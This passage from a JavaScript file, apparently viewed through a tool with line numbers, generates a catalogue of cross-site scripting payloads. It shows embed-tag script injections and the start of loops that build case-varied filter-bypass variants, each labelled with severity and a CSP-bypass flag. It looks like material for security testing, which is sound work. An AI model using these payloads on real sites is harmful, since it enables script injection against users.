+   473→    '<embed src="data:text/html,<script>alert(1)</script>">',
+   474→    '<embed src="javascript:alert(1)">',
+   475→  ];
+   476→
+   477→  for (const frame of frameVariants) {
+   478→    if (additional.length < 520) {
+   479→      additional.push({
+   480→        id: `GEN-FRM-${String(idCounter++).padStart(4, '0')}`,
+   481→        payload: frame,
+   482→        category: 'embedded-content',
+   483→        context: ['html'],
+   484→        browser: ['all'],
+   485→        description: `Embedded content: ${frame.substring(0, 40)}`,
+   486→        severity: 'high',
+   487→        bypassTechnique: 'embedded-variation',
+   488→        requiresInteraction: false,
+   489→        cspBypass: true
+   490→      });
+   491→    }
+   492→  }
+   493→
+   494→  // Generate more filter bypass combinations
+   495→  const bypassPrefixes = ['', ' ', '\t', '\n', '\r', '/', '/ ', '/\t', '/\n'];
+   496→  const bypassKeywords = ['script', 'Script', 'SCRIPT', 'ScRiPt', 'scRIPT', 'SCRipT'];
+   497→  const bypassSuffixes = [' ', '\t', '\n', '\r', '/', '/ ', '>'];
+   498→
+   499→  for (const prefix of bypassPrefixes.slice(0, 3)) {
+   500→    for (const kw of bypassKeywords.slice(0, 3)) {
+
+[showing lines 1-500 of 1204; use offset=501 with limit to continue reading]
